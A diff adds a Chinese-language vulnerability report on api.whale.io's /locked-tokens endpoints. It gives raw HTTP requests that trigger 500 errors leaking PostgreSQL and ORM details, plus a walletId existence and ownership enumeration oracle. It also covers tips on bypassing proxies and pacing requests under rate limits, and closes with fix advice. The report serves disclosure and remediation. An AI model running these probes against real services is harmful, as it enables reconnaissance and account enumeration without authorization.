@@ -1,0 +1,115 @@
+# Whale.io /locked-tokens 未捕获异常 500 原文回显
+
+## 目标
+- 主机: api.whale.io (TLS 443)
+- 端点: POST /locked-tokens , PATCH /locked-tokens/{walletId}
+- 栈线索: Node/Fastify + PostgreSQL（由错误原文推断）
+
+## 前置
+1. 一个可用玩家会话 Cookie `token_v2`（自助注册 POST /auth/user 即下发，或用受控账号）。
+2. 请求头固定：
+   - `X-Device: WEB`
+   - `X-Lang: en`
+   - `Content-Type: application/json`
+3. 直连源站：`curl --noproxy '*'`，或 python requests `trust_env=False`。
+   走代理会落到不同 Cloudflare 边缘，回显可能不一致。
+4. 串行、每请求间隔 ≥1.5s，避免边缘 429。
+
+## 复现 1：float 金额 → PostgreSQL bigint 转换错误原文
+
+```
+POST /locked-tokens HTTP/1.1
+Host: api.whale.io
+Cookie: token_v2=<REDACTED>
+X-Device: WEB
+X-Lang: en
+Content-Type: application/json
+
+{"amount":10000.5,"ruleId":4}
+```
+
+响应：
+
+```
+HTTP/1.1 500 Internal Server Error
+Content-Type: application/json
+
+{"message":"invalid input syntax for type bigint: \"10000.5\""}
+```
+
+判据：HTTP 500 且 message 为 PostgreSQL 类型转换报错原文 ⇒ 金额未做类型校验，
+直接作为参数落到 PG 的 `bigint` 转换，后端数据库类型与参数落地方式泄露。
+
+## 复现 2：超余额锁仓 → 扣减实现错误原文（且无副作用）
+
+先读余额：`GET /balance`（本测试账户为 49999990000 raw 单位）。
+
+```
+POST /locked-tokens HTTP/1.1
+Host: api.whale.io
+Cookie: token_v2=<REDACTED>
+X-Device: WEB
+X-Lang: en
+Content-Type: application/json
+
+{"amount":49999990001,"ruleId":4}
+```
+
+响应：
+
+```
+HTTP/1.1 500 Internal Server Error
+
+{"message":"Cannot change user balance to negative value"}
+```
+
+复核：
+- `GET /locked-tokens` → 无新增锁仓记录
+- `GET /balance` → 仍为 49999990000
+
+判据：余额不足本应返回 4xx（余额不足），实际以 500 内部错误收场；
+错误文案暴露"锁仓 = 从余额扣减"的实现，异常发生在扣款阶段且事务未产生副作用
+（不构成资金影响，仅实现泄露 + 探测面）。
+
+## 复现 3：不存在 walletId → 未捕获空指针，可做存在性/归属预言机
+
+```
+PATCH /locked-tokens/99999999 HTTP/1.1
+Host: api.whale.io
+Cookie: token_v2=<REDACTED>
+X-Device: WEB
+X-Lang: en
+```
+
+```
+HTTP/1.1 500 Internal Server Error
+
+{"message":"Cannot read properties of undefined (reading 'createdAt')"}
+```
+
+三态对照（PATCH，无 body）：
+
+| walletId | 状态 | 响应 |
+|---|---|---|
+| 99999999（不存在） | 500 | `Cannot read properties of undefined (reading 'createdAt')` |
+| 1（存在，非本人） | 401 | `{"message":"Unauthorized access"}` |
+| 828（存在，本人，未到期） | 406 | `{"message":"wallet is locked"}` |
+
+判据：500 只对不存在的 walletId 触发，读取 `createdAt` 前未判空；
+结合 401/406 差异可枚举 walletId 是否存在、以及是否为本人持有。
+泄露内部字段名 `createdAt`（ORM 实体形状）。
+
+## 结论与影响
+- 分类：info-leak / low。
+- 泄露内容：后端数据库为 PostgreSQL、金额以 bigint 存储、锁仓走余额扣减、
+  锁仓实体含 `createdAt` 字段。
+- 用途：内部实现还原 + walletId 枚举预言机；**不构成资金或越权影响**。
+- 修复建议：
+  1. 金额入参仅接受整数 raw 单位，做显式类型/范围校验；
+  2. 资源不存在返回 404 而非 500；
+  3. 扣款前校验余额并返回 4xx 业务错误；
+  4. 统一 500 泛化文案，禁止把驱动/ORM 错误透传给客户端。
+
+## 原始留档
+- 探测脚本与输出：工作目录 `i21390/probe_edge.py`、`probe_rules.py`、`probe_override.py`
+  及 `probe_*.json`（2026-11-10 18:20-19:35 UTC）。
